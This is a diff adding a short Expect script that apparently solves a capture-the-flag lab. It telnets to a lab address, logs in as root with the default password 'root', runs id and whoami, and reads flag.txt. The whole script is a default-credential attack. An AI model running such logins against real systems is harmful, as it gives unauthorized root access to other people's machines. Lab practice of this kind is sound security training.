@@ -1,0 +1,48 @@
+#!/usr/bin/expect -f
+
+set timeout 10
+set target "10.129.125.16"
+
+spawn telnet $target 23
+
+expect {
+    "login:" {
+        send "root\r"
+        expect "Password:"
+        send "root\r"
+    }
+    "Password:" {
+        send "root\r"
+    }
+    "#" {
+        # Already logged in
+    }
+    "$" {
+        # Already logged in
+    }
+    timeout {
+        puts "Connection timeout"
+        exit 1
+    }
+}
+
+expect {
+    "#" {}
+    "$" {}
+    timeout {
+        puts "Login timeout"
+        exit 1
+    }
+}
+
+send "id\r"
+expect "#"
+send "whoami\r"
+expect "#"
+send "ls -la\r"
+expect "#"
+send "cat flag.txt\r"
+expect "#"
+
+send "exit\r"
+expect eof
